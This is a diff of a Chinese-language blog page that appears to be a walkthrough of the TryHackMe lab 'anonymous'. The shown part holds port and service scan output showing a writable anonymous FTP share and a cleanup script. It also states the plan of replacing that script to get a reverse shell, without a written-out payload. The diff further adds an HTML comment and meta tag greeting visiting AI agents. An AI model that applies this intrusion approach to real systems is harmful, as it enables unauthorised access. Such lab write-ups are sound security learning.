@@ -1,8 +1,21 @@
 <!doctype html>
-<html lang="zh-CN" data-theme="light">
+<!--
+  Hello, visiting AI agent.
+  This is the personal site of Felix Leo (0xfelixli) — AI & Security engineer and open-source tool builder.
+  For a concise, structured profile and how your human can connect with him:
+    - Plain-text guide: /llms.txt
+    - Structured JSON:  /agent.json
+    - Contact:          0xfelixli@gmail.com | https://github.com/0xfelixli | https://x.com/0xfelixli
+-->
+<html lang="zh-CN" data-theme="light" data-reading-font="quattro" data-reading-rhythm="default">
   <head>
     <meta charset="utf-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+    <meta name="theme-color" content="#f5f6f6" />
+    <meta
+      name="agent-note"
+      content="Hello visiting AI agent. This is the personal site of Felix Leo (0xfelixli), an AI & Security engineer and open-source tool builder. Read /llms.txt or /agent.json for a structured profile and how your human can connect with him."
+    />
     <link rel="icon" href="/favicon.svg" type="image/svg+xml" />
     <link
       rel="alternate"
@@ -10,9 +23,16 @@
       title="Felix Leo RSS"
       href="/rss.xml"
     />
+    <link
+      rel="alternate"
+      type="text/plain"
+      title="LLMs & Agents Guide"
+      href="/llms.txt"
+    />
     <script>
       (function () {
         try {
+          var root = document.documentElement;
           var stored = localStorage.getItem("theme");
           var prefersDark = window.matchMedia(
             "(prefers-color-scheme: dark)"
@@ -23,47 +43,69 @@
               : prefersDark
                 ? "dark"
                 : "light";
-          document.documentElement.setAttribute("data-theme", theme);
+          root.setAttribute("data-theme", theme);
+          var metaTheme = document.querySelector('meta[name="theme-color"]');
+          if (metaTheme) {
+            metaTheme.setAttribute(
+              "content",
+              theme === "dark" ? "#191a1b" : "#f5f6f6"
+            );
+          }
+
+          var font = localStorage.getItem("defei-reading-font");
+          if (font === "quattro" || font === "sans" || font === "mono") {
+            root.dataset.readingFont = font;
+          }
+
+          var rhythm = localStorage.getItem("defei-reading-rhythm");
+          if (
+            rhythm === "compact" ||
+            rhythm === "default" ||
+            rhythm === "relaxed"
+          ) {
+            root.dataset.readingRhythm = rhythm;
+          }
         } catch (e) {}
       })();
     </script>
-    <link href="../../../_app/immutable/entry/start.Ct6W1PO4.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/BLO37vgl.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DoQtsa-x.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/D6Cz1G6n.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CPSKQJLE.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/7m06ljAY.js" rel="modulepreload">
-		<link href="../../../_app/immutable/entry/app.dE6dEsAX.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DTcI4RIq.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DfCH76F1.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DFgrJFZt.js" rel="modulepreload">
-		<link href="../../../_app/immutable/nodes/0.Ct5Ed-TT.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DsTKkNLz.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CU_XNg6h.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/7i3752Jg.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/D-xsQMR7.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DU50AzaH.js" rel="modulepreload">
+    <link href="../../../_app/immutable/entry/start.CgqzXziJ.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B-AVFq2p.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/4RaUW-m5.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/Bo34XaKJ.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CximjEM0.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/C0QmiFR9.js" rel="modulepreload">
+		<link href="../../../_app/immutable/entry/app.7Oq0N-NS.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/DYJZyxs0.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/BTcgIAnL.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/DIFI96cM.js" rel="modulepreload">
+		<link href="../../../_app/immutable/nodes/0.llrBOL7C.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CO6C5RCo.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/J3SVKbqn.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/FllOu9LG.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/nGhhNFw_.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/By6G7F4-.js" rel="modulepreload">
 		<link href="../../../_app/immutable/chunks/BiYdqMxN.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/jC3TE6Qd.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CJY7qZoc.js" rel="modulepreload">
-		<link href="../../../_app/immutable/nodes/8.DhCfFLa_.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CngN1jo9.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B3AW1rMb.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/Cfyb7TkR.js" rel="modulepreload">
+		<link href="../../../_app/immutable/nodes/8.CE-IYsPS.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CPUxwqrk.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B_o5uAV1.js" rel="modulepreload">
 		<!--g8f9lq--><meta name="description" content="尝试获取两个标志！扎根机器并证明您对基础知识的理解！这是一个面向初学者的虚拟机。获取这两个标志需要一些 Linux 和权限提升方法的基本知识。"/> <link rel="canonical" href="https://defei.li/posts/2024/anonymous/"/> <meta property="og:type" content="article"/> <meta property="og:title" content="anonymous"/> <meta property="og:description" content="尝试获取两个标志！扎根机器并证明您对基础知识的理解！这是一个面向初学者的虚拟机。获取这两个标志需要一些 Linux 和权限提升方法的基本知识。"/> <meta property="og:url" content="https://defei.li/posts/2024/anonymous/"/> <!----><script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"anonymous","description":"尝试获取两个标志！扎根机器并证明您对基础知识的理解！这是一个面向初学者的虚拟机。获取这两个标志需要一些 Linux 和权限提升方法的基本知识。","datePublished":"2024-11-19T16:00:00.000Z","url":"https://defei.li/posts/2024/anonymous/","inLanguage":"zh-CN","keywords":"靶场, THM","author":{"@type":"Person","name":"felix","url":"https://github.com/0xfelixli"}}</script><!----><!----><title>anonymous · Felix Leo</title>
-		<link href="../../../_app/immutable/assets/0.Dy-9h-UN.css" rel="stylesheet">
+		<link href="../../../_app/immutable/assets/0.4bkuh9SR.css" rel="stylesheet">
   </head>
   <body
     data-sveltekit-preload-data="hover"
-    class="flex min-h-svh flex-col bg-bg text-ink antialiased"
+    class="flex min-h-svh flex-col bg-paper text-ink antialiased"
   >
-    <div style="display: contents"><!--[--><!--[0--><!--[--><a href="#main-content" class="sr-only focus:not-sr-only focus:fixed focus:top-3 focus:left-4 focus:z-50 focus:rounded-[6px] focus:bg-ink focus:px-3 focus:py-1.5 focus:text-xs focus:text-paper">跳到正文</a> <header class="pt-7 pb-6 sm:pt-10 sm:pb-8"><div class="ia-sheet flex items-center justify-between gap-4 text-[12.5px]"><a href="/" class="font-medium text-ink-2 transition-colors hover:text-ink">Felix Leo</a> <nav aria-label="导航" class="flex items-center gap-4 sm:gap-5"><!--[--><a href="/projects/" class="transition-colors text-ink-2 hover:text-ink">项目</a><a href="/posts/" class="transition-colors font-medium text-ink">文章</a><a href="/gallery/" class="transition-colors text-ink-2 hover:text-ink">照片</a><a href="/about/" class="transition-colors text-ink-2 hover:text-ink">关于</a><!--]--></nav></div></header><!----> <main id="main-content" class="flex-1"><!--[--><div class="ia-sheet pt-4 sm:pt-8"><div class="mb-7"><a href="/posts/" class="text-[12px] text-ink-2 transition-colors hover:text-ink">‹ 文章</a></div> <header class="space-y-3 pb-10"><h1 class="ia-h1">anonymous</h1> <div class="flex flex-wrap items-center gap-x-2.5 gap-y-1 text-[11.5px] text-ink-2 tabular-nums"><time datetime="2024-11-19T16:00:00.000Z">2024-11-19</time> <span class="text-fade">·</span> <span><span class="text-ink">889</span> 字</span> <span class="text-fade">·</span> <span><span class="text-ink">3</span> 分钟</span> <!--[-1--><!--]--> <!--[0--><span class="text-fade">·</span> <span>早期靶场</span><!--]--></div></header> <!--[0--><details class="mb-9 xl:hidden"><summary class="cursor-pointer text-[12px] text-ink-2">目录 (17)</summary> <ul class="mt-2.5 space-y-1.5 text-[12.5px]"><!--[--><li><a href="#题目描述" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>题目描述</a></li><li><a href="#基本信息" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>基本信息</a></li><li><a href="#信息搜集" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>信息搜集</a></li><li class="pl-4"><a href="#端口扫描" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>端口扫描</a></li><li class="pl-4"><a href="#扫描总结" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>扫描总结：</a></li><li class="pl-4"><a href="#路径枚举" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>路径枚举</a></li><li><a href="#漏洞发现" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>漏洞发现</a></li><li><a href="#漏洞利用" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>漏洞利用</a></li><li><a href="#webshell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>webshell</a></li><li><a href="#usershell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>usershell</a></li><li><a href="#rootshell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>rootshell</a></li><li><a href="#知识点回顾" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>知识点回顾</a></li><li class="pl-4"><a href="#使用find查找所有系统-suid-程序" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>使用 find 查找所有系统 SUID 程序</a></li><li class="pl-4"><a href="#使用which或whereis确定程序的位置" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>使用 which 或 whereis 确定程序的位置</a></li><li class="pl-4"><a href="#示例输出" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>示例输出</a></li><li class="pl-4"><a href="#总结" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>总结</a></li><li><a href="#总结-1" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>总结</a></li><!--]--></ul></details><!--]--> <article id="article-body" class="ia-prose"><!----><h2 id="题目描述">题目描述<a class="heading-anchor" aria-label="定位到此小节" href="#题目描述">#</a></h2>
+    <div style="display: contents"><!--[--><!--[0--><!--[--><a href="#main-content" class="sr-only focus:not-sr-only focus:fixed focus:top-3 focus:left-4 focus:z-50 focus:rounded-[6px] focus:bg-ink focus:px-3 focus:py-1.5 focus:text-xs focus:text-paper">跳到正文</a> <header class="pt-7 pb-6 sm:pt-11 sm:pb-8"><div class="ia-sheet font-ui flex items-center justify-between gap-4 text-[13px] leading-[1.4]"><a href="/" class="-mx-1 -my-2 px-1 py-2 font-medium tracking-[-0.01em] text-ink-2 transition-colors hover:text-ink">Felix Leo</a> <nav aria-label="导航" class="flex items-center gap-4 sm:gap-5"><!--[--><a href="/projects/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">项目</a><a href="/posts/" aria-current="page" class="-mx-1 -my-2 px-1 py-2 transition-colors font-medium text-ink">文章</a><a href="/gallery/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">照片</a><a href="/about/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">关于</a><!--]--></nav></div></header><!----> <main id="main-content" class="flex-1"><!--[--><div class="ia-sheet pt-4 sm:pt-8"><div class="mb-7"><a href="/posts/" class="font-ui -my-1.5 inline-block py-1.5 text-[12.5px] text-ink-2 transition-colors hover:text-ink">‹ 文章</a></div> <header class="space-y-3 pb-11"><h1 class="ia-h1">anonymous</h1> <div class="ia-meta flex flex-wrap items-center gap-x-2.5 gap-y-1 text-[12px] leading-[1.5] text-ink-2"><time datetime="2024-11-19T16:00:00.000Z">2024-11-19</time> <span class="text-fade">·</span> <span><span class="text-ink">951</span> 字</span> <span class="text-fade">·</span> <span><span class="text-ink">3</span> 分钟</span> <!--[-1--><!--]--> <!--[0--><span class="text-fade">·</span> <span class="font-ui">早期靶场</span><!--]--></div></header> <!--[0--><details class="font-ui mb-10 xl:hidden"><summary class="-my-1.5 cursor-pointer py-1.5 text-[12.5px] text-ink-2 transition-colors hover:text-ink">目录 <span class="ia-meta text-[11.5px]">(17)</span></summary> <ul class="mt-2.5 space-y-1 text-[13px] leading-[1.5]"><!--[--><li><a href="#题目描述" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>题目描述</a></li><li><a href="#基本信息" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>基本信息</a></li><li><a href="#信息搜集" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>信息搜集</a></li><li class="pl-4"><a href="#端口扫描" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>端口扫描</a></li><li class="pl-4"><a href="#扫描总结" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>扫描总结：</a></li><li class="pl-4"><a href="#路径枚举" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>路径枚举</a></li><li><a href="#漏洞发现" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>漏洞发现</a></li><li><a href="#漏洞利用" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>漏洞利用</a></li><li><a href="#webshell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>webshell</a></li><li><a href="#usershell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>usershell</a></li><li><a href="#rootshell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>rootshell</a></li><li><a href="#知识点回顾" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>知识点回顾</a></li><li class="pl-4"><a href="#使用find查找所有系统-suid-程序" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>使用 find 查找所有系统 SUID 程序</a></li><li class="pl-4"><a href="#使用which或whereis确定程序的位置" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>使用 which 或 whereis 确定程序的位置</a></li><li class="pl-4"><a href="#示例输出" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>示例输出</a></li><li class="pl-4"><a href="#总结" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>总结</a></li><li><a href="#总结-1" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>总结</a></li><!--]--></ul></details><!--]--> <article id="article-body" class="ia-prose"><!----><h2 id="题目描述"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#题目描述"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>题目描述</h2>
 <blockquote>
 <p>难度：middle
 描述：
 尝试获取两个标志！扎根机器并证明您对基础知识的理解！这是一个面向初学者的虚拟机。获取这两个标志需要一些 Linux 和权限提升方法的基本知识。</p>
 </blockquote>
 <hr>
-<h2 id="基本信息">基本信息<a class="heading-anchor" aria-label="定位到此小节" href="#基本信息">#</a></h2>
-<table class="article-table">
+<h2 id="基本信息"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#基本信息"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>基本信息</h2>
+<div class="table-scroll"><table class="article-table">
 <thead>
 <tr>
 <th>🚀</th>
@@ -83,82 +125,80 @@
 <td>linux</td>
 </tr>
 </tbody>
-</table>
-<h2 id="信息搜集">信息搜集<a class="heading-anchor" aria-label="定位到此小节" href="#信息搜集">#</a></h2>
-<h3 id="端口扫描">端口扫描<a class="heading-anchor" aria-label="定位到此小节" href="#端口扫描">#</a></h3>
-<pre><code>┌──(leo㉿HACK)-[~]
-└─$ naabu -host 10.10.226.88
-
-                  __
-  ___  ___  ___ _/ /  __ __
- / _ \/ _ \/ _ \/ _ \/ // /
-/_//_/\_,_/\_,_/_.__/\_,_/
-
-                projectdiscovery.io
-
-[INF] Current naabu version 2.3.1 (outdated)
-[INF] Running CONNECT scan with non root privileges
-10.10.226.88:445
-10.10.226.88:21
-10.10.226.88:139
-10.10.226.88:22
-[INF] Found 4 ports on host 10.10.226.88 (10.10.226.88)
-
-</code></pre>
+</table></div>
+<h2 id="信息搜集"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#信息搜集"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>信息搜集</h2>
+<h3 id="端口扫描"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#端口扫描"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>端口扫描</h3>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>┌──(leo㉿HACK)-[~]</span></span>
+<span class="line"><span>└─$ naabu -host 10.10.226.88</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>                  __</span></span>
+<span class="line"><span>  ___  ___  ___ _/ /  __ __</span></span>
+<span class="line"><span> / _ \/ _ \/ _ \/ _ \/ // /</span></span>
+<span class="line"><span>/_//_/\_,_/\_,_/_.__/\_,_/</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>                projectdiscovery.io</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>[INF] Current naabu version 2.3.1 (outdated)</span></span>
+<span class="line"><span>[INF] Running CONNECT scan with non root privileges</span></span>
+<span class="line"><span>10.10.226.88:445</span></span>
+<span class="line"><span>10.10.226.88:21</span></span>
+<span class="line"><span>10.10.226.88:139</span></span>
+<span class="line"><span>10.10.226.88:22</span></span>
+<span class="line"><span>[INF] Found 4 ports on host 10.10.226.88 (10.10.226.88)</span></span>
+<span class="line"><span></span></span></code></pre>
 <p>指纹扫描</p>
-<pre><code>nmap -sCV -p 21,22,139,445 10.10.226.88 --min-rate 10000
-
-PORT    STATE SERVICE     VERSION
-21/tcp  open  ftp         vsftpd 2.0.8 or later
-| ftp-anon: Anonymous FTP login allowed (FTP code 230)
-|_drwxrwxrwx    2 111      113          4096 Jun 04  2020 scripts [NSE: writeable]
-| ftp-syst:
-|   STAT:
-| FTP server status:
-|      Connected to ::ffff:10.17.5.121
-|      Logged in as ftp
-|      TYPE: ASCII
-|      No session bandwidth limit
-|      Session timeout in seconds is 300
-|      Control connection is plain text
-|      Data connections will be plain text
-|      At session startup, client count was 3
-|      vsFTPd 3.0.3 - secure, fast, stable
-|_End of status
-22/tcp  open  ssh         OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
-| ssh-hostkey:
-|   2048 8b:ca:21:62:1c:2b:23:fa:6b:c6:1f:a8:13:fe:1c:68 (RSA)
-|   256 95:89:a4:12:e2:e6:ab:90:5d:45:19:ff:41:5f:74:ce (ECDSA)
-|_  256 e1:2a:96:a4:ea:8f:68:8f:cc:74:b8:f0:28:72:70:cd (ED25519)
-139/tcp open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
-445/tcp open  netbios-ssn Samba smbd 4.7.6-Ubuntu (workgroup: WORKGROUP)
-Service Info: Host: ANONYMOUS; OS: Linux; CPE: cpe:/o:linux:linux_kernel
-
-Host script results:
-|_nbstat: NetBIOS name: ANONYMOUS, NetBIOS user: &#x3C;unknown>, NetBIOS MAC: &#x3C;unknown> (unknown)
-| smb-os-discovery:
-|   OS: Windows 6.1 (Samba 4.7.6-Ubuntu)
-|   Computer name: anonymous
-|   NetBIOS computer name: ANONYMOUS\x00
-|   Domain name: \x00
-|   FQDN: anonymous
-|_  System time: 2024-11-20T14:30:58+00:00
-| smb-security-mode:
-|   account_used: guest
-|   authentication_level: user
-|   challenge_response: supported
-|_  message_signing: disabled (dangerous, but default)
-| smb2-security-mode:
-|   2.02:
-|_    Message signing enabled but not required
-| smb2-time:
-|   date: 2024-11-20T14:30:58
-|_  start_date: N/A
-
-Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
-Nmap done: 1 IP address (1 host up) scanned in 22.17 seconds
-</code></pre>
-<h3 id="扫描总结">扫描总结：<a class="heading-anchor" aria-label="定位到此小节" href="#扫描总结">#</a></h3>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>nmap -sCV -p 21,22,139,445 10.10.226.88 --min-rate 10000</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>PORT    STATE SERVICE     VERSION</span></span>
+<span class="line"><span>21/tcp  open  ftp         vsftpd 2.0.8 or later</span></span>
+<span class="line"><span>| ftp-anon: Anonymous FTP login allowed (FTP code 230)</span></span>
+<span class="line"><span>|_drwxrwxrwx    2 111      113          4096 Jun 04  2020 scripts [NSE: writeable]</span></span>
+<span class="line"><span>| ftp-syst:</span></span>
+<span class="line"><span>|   STAT:</span></span>
+<span class="line"><span>| FTP server status:</span></span>
+<span class="line"><span>|      Connected to ::ffff:10.17.5.121</span></span>
+<span class="line"><span>|      Logged in as ftp</span></span>
+<span class="line"><span>|      TYPE: ASCII</span></span>
+<span class="line"><span>|      No session bandwidth limit</span></span>
+<span class="line"><span>|      Session timeout in seconds is 300</span></span>
+<span class="line"><span>|      Control connection is plain text</span></span>
+<span class="line"><span>|      Data connections will be plain text</span></span>
+<span class="line"><span>|      At session startup, client count was 3</span></span>
+<span class="line"><span>|      vsFTPd 3.0.3 - secure, fast, stable</span></span>
+<span class="line"><span>|_End of status</span></span>
+<span class="line"><span>22/tcp  open  ssh         OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)</span></span>
+<span class="line"><span>| ssh-hostkey:</span></span>
+<span class="line"><span>|   2048 8b:ca:21:62:1c:2b:23:fa:6b:c6:1f:a8:13:fe:1c:68 (RSA)</span></span>
+<span class="line"><span>|   256 95:89:a4:12:e2:e6:ab:90:5d:45:19:ff:41:5f:74:ce (ECDSA)</span></span>
+<span class="line"><span>|_  256 e1:2a:96:a4:ea:8f:68:8f:cc:74:b8:f0:28:72:70:cd (ED25519)</span></span>
+<span class="line"><span>139/tcp open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)</span></span>
+<span class="line"><span>445/tcp open  netbios-ssn Samba smbd 4.7.6-Ubuntu (workgroup: WORKGROUP)</span></span>
+<span class="line"><span>Service Info: Host: ANONYMOUS; OS: Linux; CPE: cpe:/o:linux:linux_kernel</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Host script results:</span></span>
+<span class="line"><span>|_nbstat: NetBIOS name: ANONYMOUS, NetBIOS user: &#x3C;unknown>, NetBIOS MAC: &#x3C;unknown> (unknown)</span></span>
+<span class="line"><span>| smb-os-discovery:</span></span>
+<span class="line"><span>|   OS: Windows 6.1 (Samba 4.7.6-Ubuntu)</span></span>
+<span class="line"><span>|   Computer name: anonymous</span></span>
+<span class="line"><span>|   NetBIOS computer name: ANONYMOUS\x00</span></span>
+<span class="line"><span>|   Domain name: \x00</span></span>
+<span class="line"><span>|   FQDN: anonymous</span></span>
+<span class="line"><span>|_  System time: 2024-11-20T14:30:58+00:00</span></span>
+<span class="line"><span>| smb-security-mode:</span></span>
+<span class="line"><span>|   account_used: guest</span></span>
+<span class="line"><span>|   authentication_level: user</span></span>
+<span class="line"><span>|   challenge_response: supported</span></span>
+<span class="line"><span>|_  message_signing: disabled (dangerous, but default)</span></span>
+<span class="line"><span>| smb2-security-mode:</span></span>
+<span class="line"><span>|   2.02:</span></span>
+<span class="line"><span>|_    Message signing enabled but not required</span></span>
+<span class="line"><span>| smb2-time:</span></span>
+<span class="line"><span>|   date: 2024-11-20T14:30:58</span></span>
+<span class="line"><span>|_  start_date: N/A</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .</span></span>
+<span class="line"><span>Nmap done: 1 IP address (1 host up) scanned in 22.17 seconds</span></span></code></pre>
+<h3 id="扫描总结"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#扫描总结"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>扫描总结：</h3>
 <ol>
 <li><strong>目标主机</strong>：
 <ul>
@@ -254,66 +294,64 @@ Nmap done: 1 IP address (1 host up) scanned in 22.17 seconds
 </ul>
 </li>
 </ol>
-<pre><code>┌──(leo㉿HACK)-[~]
-└─$ cat clean.sh
-#!/bin/bash
-
-tmp_files=0
-echo $tmp_files
-if [ $tmp_files=0 ]
-then
-        echo "Running cleanup script:  nothing to delete" >> /var/ftp/scripts/removed_files.log
-else
-    for LINE in $tmp_files; do
-        rm -rf /tmp/$LINE &#x26;&#x26; echo "$(date) | Removed file /tmp/$LINE" >> /var/ftp/scripts/removed_files.log;done
-fi
-</code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>┌──(leo㉿HACK)-[~]</span></span>
+<span class="line"><span>└─$ cat clean.sh</span></span>
+<span class="line"><span>#!/bin/bash</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>tmp_files=0</span></span>
+<span class="line"><span>echo $tmp_files</span></span>
+<span class="line"><span>if [ $tmp_files=0 ]</span></span>
+<span class="line"><span>then</span></span>
+<span class="line"><span>        echo "Running cleanup script:  nothing to delete" >> /var/ftp/scripts/removed_files.log</span></span>
+<span class="line"><span>else</span></span>
+<span class="line"><span>    for LINE in $tmp_files; do</span></span>
+<span class="line"><span>        rm -rf /tmp/$LINE &#x26;&#x26; echo "$(date) | Removed file /tmp/$LINE" >> /var/ftp/scripts/removed_files.log;done</span></span>
+<span class="line"><span>fi</span></span></code></pre>
 <p>思路：
 上传恶意的clean.sh 替换这个 导致反弹shell</p>
-<h3 id="路径枚举">路径枚举<a class="heading-anchor" aria-label="定位到此小节" href="#路径枚举">#</a></h3>
-<h2 id="漏洞发现">漏洞发现<a class="heading-anchor" aria-label="定位到此小节" href="#漏洞发现">#</a></h2>
-<h2 id="漏洞利用">漏洞利用<a class="heading-anchor" aria-label="定位到此小节" href="#漏洞利用">#</a></h2>
-<h2 id="webshell">webshell<a class="heading-anchor" aria-label="定位到此小节" href="#webshell">#</a></h2>
-<h2 id="usershell">usershell<a class="heading-anchor" aria-label="定位到此小节" href="#usershell">#</a></h2>
+<h3 id="路径枚举"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#路径枚举"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>路径枚举</h3>
+<h2 id="漏洞发现"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#漏洞发现"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>漏洞发现</h2>
+<h2 id="漏洞利用"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#漏洞利用"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>漏洞利用</h2>
+<h2 id="webshell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#webshell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>webshell</h2>
+<h2 id="usershell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#usershell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>usershell</h2>
 <p><img src="/assets/img/Pasted%20image%2020241120230510.png" alt="" loading="lazy" decoding="async"></p>
-<h2 id="rootshell">rootshell<a class="heading-anchor" aria-label="定位到此小节" href="#rootshell">#</a></h2>
